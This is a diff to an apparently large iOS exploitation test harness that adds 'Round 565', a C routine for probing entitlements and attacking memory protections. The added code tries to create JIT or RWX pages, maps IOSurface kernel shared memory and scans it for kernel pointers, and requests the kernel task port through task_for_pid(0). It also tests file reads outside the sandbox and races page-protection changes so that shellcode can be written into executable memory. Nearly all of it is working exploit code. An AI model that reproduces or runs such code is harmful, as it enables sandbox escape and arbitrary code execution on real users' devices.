@@ -34131,6 +34131,213 @@ void r564_targeted_exploit(void) {
 }
 
 /* ============================================================
+ * Round 565: JIT + SPTM + Entitlement Probe
+ *
+ * Tests whether dev-signing entitlements unlock new primitives:
+ * - com.apple.security.cs.allow-jit → MAP_JIT
+ * - dynamic-codesigning → CS_DEBUGGED
+ * - com.apple.private.security.no-sandbox → sandbox escape
+ * Then combines JIT + SPTM race for code execution primitive.
+ * ============================================================ */
+void r565_jit_sptm_probe(void) {
+    rlog("=== Round 565: JIT + SPTM + Entitlement Probe ===\n\n");
+
+    /* Phase 1: Test JIT entitlement */
+    rlog("--- Phase 1: MAP_JIT test ---\n");
+    void *jit_page = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE,
+                          MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT, -1, 0);
+    if (jit_page == MAP_FAILED) {
+        rlog("  MAP_JIT: FAILED (errno=%d: %s)\n", errno, strerror(errno));
+        rlog("  Trying without MAP_JIT (RWX)...\n");
+        jit_page = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE | PROT_EXEC,
+                        MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        if (jit_page == MAP_FAILED) {
+            rlog("  RWX mmap: FAILED (errno=%d: %s)\n", errno, strerror(errno));
+        } else {
+            rlog("  RWX mmap: SUCCESS at %p\n", jit_page);
+            rlog("  *** DIRECT RWX MAPPING AVAILABLE ***\n");
+        }
+    } else {
+        rlog("  MAP_JIT: SUCCESS at %p\n", jit_page);
+
+        /* Write a NOP sled + RET to the JIT page */
+        uint32_t *code = (uint32_t *)jit_page;
+        /* Toggle to writable first (pthread_jit_write_protect_np) */
+#if __has_include(<pthread/jit_private.h>)
+        pthread_jit_write_protect_np(0); /* writable */
+#endif
+        code[0] = 0xD503201F; /* NOP */
+        code[1] = 0xD503201F; /* NOP */
+        code[2] = 0xD503201F; /* NOP */
+        code[3] = 0xD503201F; /* NOP */
+        code[4] = 0xD2800000; /* MOV X0, #0 */
+        code[5] = 0xD65F03C0; /* RET */
+#if __has_include(<pthread/jit_private.h>)
+        pthread_jit_write_protect_np(1); /* executable */
+#endif
+        /* Try to make it executable */
+        int mpret = mprotect(jit_page, 0x4000, PROT_READ | PROT_EXEC);
+        rlog("  mprotect(RX): %s (errno=%d)\n",
+             mpret == 0 ? "SUCCESS" : "FAILED", mpret == 0 ? 0 : errno);
+
+        if (mpret == 0) {
+            /* Try calling it */
+            typedef int (*jit_fn_t)(void);
+            jit_fn_t fn = (jit_fn_t)jit_page;
+            int result = fn();
+            rlog("  *** JIT CODE EXECUTION SUCCESS! Returned: %d ***\n", result);
+        }
+    }
+
+    /* Phase 2: Test sandbox state */
+    rlog("\n--- Phase 2: Sandbox probe with new entitlements ---\n");
+
+    /* Test IOKit access */
+    io_service_t surface_svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+        IOServiceMatching("IOSurfaceRoot"));
+    rlog("  IOSurfaceRoot service: %s (port=%d)\n",
+         surface_svc ? "FOUND" : "NOT FOUND", surface_svc);
+
+    if (surface_svc) {
+        io_connect_t conn = 0;
+        kern_return_t kr = IOServiceOpen(surface_svc, mach_task_self(), 0, &conn);
+        rlog("  IOSurfaceRoot open: 0x%x (conn=%d)\n", kr, conn);
+        if (kr == KERN_SUCCESS) {
+            /* Try IOConnectMapMemory64 — the one that was blocked */
+            mach_vm_address_t addr = 0;
+            mach_vm_size_t size = 0;
+            kr = IOConnectMapMemory64(conn, 0, mach_task_self(), &addr, &size,
+                                      kIOMapAnywhere);
+            rlog("  IOConnectMapMemory64: 0x%x (addr=0x%llx, size=0x%llx)\n",
+                 kr, (unsigned long long)addr, (unsigned long long)size);
+            if (kr == KERN_SUCCESS && size > 0) {
+                rlog("  *** IOSURFACE KERNEL SHARED MEMORY MAPPED! ***\n");
+                /* Scan for kernel pointers */
+                uint64_t *km = (uint64_t *)addr;
+                int kptr_count = 0;
+                int max_scan = (int)(size / 8);
+                if (max_scan > 4096) max_scan = 4096;
+                for (int w = 0; w < max_scan; w++) {
+                    if ((km[w] & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                        if (kptr_count < 10) {
+                            rlog("    [+0x%x] = 0x%llx\n", w*8, (unsigned long long)km[w]);
+                        }
+                        kptr_count++;
+                    }
+                }
+                rlog("  Kernel pointers in mapped memory: %d\n", kptr_count);
+            }
+            IOServiceClose(conn);
+        }
+        IOObjectRelease(surface_svc);
+    }
+
+    /* Test task_for_pid */
+    mach_port_t tfp = MACH_PORT_NULL;
+    kern_return_t kr = task_for_pid(mach_task_self(), 0, &tfp);
+    rlog("  task_for_pid(0): 0x%x (port=%d)\n", kr, tfp);
+    if (kr == KERN_SUCCESS) {
+        rlog("  *** KERNEL TASK PORT ACQUIRED! ***\n");
+    }
+
+    /* Test processor_set_tasks */
+    mach_port_t pset = MACH_PORT_NULL, pset_priv = MACH_PORT_NULL;
+    kr = processor_set_default(mach_host_self(), &pset);
+    if (kr == KERN_SUCCESS) {
+        kr = host_processor_set_priv(mach_host_self(), pset, &pset_priv);
+        rlog("  host_processor_set_priv: 0x%x\n", kr);
+        if (kr == KERN_SUCCESS) {
+            rlog("  *** PROCESSOR SET PRIV PORT ACQUIRED! ***\n");
+        }
+    }
+
+    /* Test file access outside sandbox */
+    FILE *f = fopen("/etc/passwd", "r");
+    rlog("  /etc/passwd: %s\n", f ? "READABLE" : "DENIED");
+    if (f) fclose(f);
+    f = fopen("/var/mobile/Library/Preferences/.GlobalPreferences.plist", "r");
+    rlog("  GlobalPreferences.plist: %s\n", f ? "READABLE" : "DENIED");
+    if (f) fclose(f);
+    f = fopen("/var/db/diagnostics/Persist", "r");
+    rlog("  diagnostics/Persist: %s\n", f ? "READABLE" : "DENIED");
+    if (f) fclose(f);
+
+    /* Phase 3: JIT + SPTM combined primitive */
+    rlog("\n--- Phase 3: JIT + SPTM race combined ---\n");
+    if (jit_page != MAP_FAILED) {
+        rlog("  Strategy: Use SPTM race to write to JIT page while\n");
+        rlog("  it has RX protection, achieving arbitrary code exec\n\n");
+
+        /* Make JIT page RX (read+exec only, NOT writable) */
+        int mp = mprotect(jit_page, 0x4000, PROT_READ | PROT_EXEC);
+        rlog("  mprotect(JIT, RX): %s\n", mp == 0 ? "OK" : "FAILED");
+
+        if (mp == 0) {
+            /* Race: try to vm_write shellcode while page is RX */
+            /* Our shellcode: MOV X0, #42; RET */
+            uint32_t shellcode[] = {
+                0xD2800540, /* MOV X0, #42 */
+                0xD65F03C0, /* RET */
+            };
+
+            static volatile mach_vm_address_t s_jit_addr;
+            static volatile int s_jit_keep_racing;
+            static volatile int s_jit_toggles;
+            s_jit_addr = (mach_vm_address_t)jit_page;
+            s_jit_keep_racing = 1;
+            s_jit_toggles = 0;
+
+            dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INTERACTIVE, 0), ^{
+                while (s_jit_keep_racing) {
+                    mach_vm_protect(mach_task_self(), s_jit_addr, 0x4000, FALSE,
+                        PROT_READ | PROT_WRITE);
+                    mach_vm_protect(mach_task_self(), s_jit_addr, 0x4000, FALSE,
+                        PROT_READ | PROT_EXEC);
+                    s_jit_toggles++;
+                }
+            });
+
+            usleep(1000);
+            int jit_wins = 0;
+            int jit_attempts = 500;
+
+            for (int a = 0; a < jit_attempts; a++) {
+                kern_return_t wkr = vm_write(mach_task_self(),
+                    (vm_address_t)jit_page,
+                    (vm_offset_t)shellcode, sizeof(shellcode));
+                if (wkr == KERN_SUCCESS) {
+                    jit_wins++;
+                    /* Try to execute immediately while still RX */
+                    mach_vm_protect(mach_task_self(), s_jit_addr, 0x4000, FALSE,
+                        PROT_READ | PROT_EXEC);
+                    typedef int (*fn_t)(void);
+                    fn_t fn = (fn_t)jit_page;
+                    int r = fn();
+                    if (r == 42) {
+                        rlog("  *** JIT + SPTM CODE EXECUTION: RETURNED 42! ***\n");
+                        rlog("  *** ARBITRARY CODE EXECUTION ACHIEVED ***\n");
+                        break;
+                    }
+                }
+                usleep(5);
+            }
+            s_jit_keep_racing = 0;
+            usleep(5000);
+
+            rlog("  JIT+SPTM race wins: %d/%d (%.1f%%)\n",
+                 jit_wins, jit_attempts, jit_wins * 100.0 / jit_attempts);
+            rlog("  Toggle iterations: %d\n", s_jit_toggles);
+        }
+    } else {
+        rlog("  Skipped — no JIT page available\n");
+    }
+
+    if (jit_page != MAP_FAILED) munmap(jit_page, 0x4000);
+
+    rlog("\n=== Round 565 complete ===\n");
+}
+
+/* ============================================================
  * Round 517: SPTM race sanity check
  * (asuka4scape Phase 2 port)
  *
@@ -114179,6 +114386,12 @@ new_modes:
             rlog("*** rounds=554: AGX direct command submission probe ***\n\n");
             fflush(stdout);
             r554_agx_direct_submit();
+            goto done;
+        }
+        if (rounds == 565) {
+            rlog("*** rounds=565: JIT + SPTM + Entitlement Probe ***\n\n");
+            fflush(stdout);
+            r565_jit_sptm_probe();
             goto done;
         }
         if (rounds == 564) {
